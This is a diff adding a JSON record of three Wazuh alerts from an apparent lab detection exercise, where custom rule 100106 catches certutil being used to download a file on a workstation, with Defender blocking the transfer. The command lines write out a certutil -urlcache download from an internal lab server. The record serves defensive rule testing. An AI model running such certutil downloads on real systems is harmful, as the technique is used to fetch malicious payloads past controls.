@@ -1,0 +1,39 @@
+{
+  "note": "Scenario 6 detection 2026-12-23. On WS01 (as alice.it), certutil -urlcache -split -f http://10.10.10.1:8000/harmless.txt. Microsoft Defender BLOCKED the download (recorded finding); the file never arrived (note the typo in the output path 'harmrless.txt' was in the live run). The 4688 process-creation events were logged first, so custom rule 100106 (level 10) fired on the command line three times (certutil relaunches itself). Wazuh does not ingest the Defender Operational channel, so the block itself is host-only. Query: rule.id 100106, last 6 min.",
+  "total": 3,
+  "alerts": [
+    {
+      "timestamp": "2026-12-23T13:50:41.129+0000",
+      "systemTime": "2026-12-23T13:50:41.3687952Z",
+      "agent": "WS01",
+      "rule": { "id": "100106", "level": 10, "mitre": "T1105", "firedtimes": 3 },
+      "newProcessName": "C:\\Windows\\System32\\certutil.exe",
+      "parentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "subjectUserName": "alice.it",
+      "commandLine": "\"C:\\WINDOWS\\system32\\certutil.exe\" -urlcache -split -f http://10.10.10.1:8000/harmless.txt C:\\Users\\Public\\harmrless.txt",
+      "description": "certutil used to download a file on WS01.lab.local [T1105]"
+    },
+    {
+      "timestamp": "2026-12-23T13:50:41.073+0000",
+      "systemTime": "2026-12-23T13:50:41.3002933Z",
+      "agent": "WS01",
+      "rule": { "id": "100106", "level": 10, "mitre": "T1105", "firedtimes": 2 },
+      "newProcessName": "C:\\Windows\\System32\\certutil.exe",
+      "parentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "subjectUserName": "alice.it",
+      "commandLine": "\"C:\\WINDOWS\\system32\\certutil.exe\" \"C:\\WINDOWS\\system32\\certutil.exe\" -urlcache -split -f http://10.10.10.1:8000/harmless.txt C:\\Users\\Public\\harmrless.txt",
+      "description": "certutil used to download a file on WS01.lab.local [T1105]"
+    },
+    {
+      "timestamp": "2026-12-23T13:50:41.044+0000",
+      "systemTime": "2026-12-23T13:50:41.2760510Z",
+      "agent": "WS01",
+      "rule": { "id": "100106", "level": 10, "mitre": "T1105", "firedtimes": 1 },
+      "newProcessName": "C:\\Windows\\System32\\certutil.exe",
+      "parentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "subjectUserName": "alice.it",
+      "commandLine": "\"C:\\WINDOWS\\system32\\certutil.exe\" -urlcache -split -f http://10.10.10.1:8000/harmless.txt C:\\Users\\Public\\harmrless.txt",
+      "description": "certutil used to download a file on WS01.lab.local [T1105]"
+    }
+  ]
+}
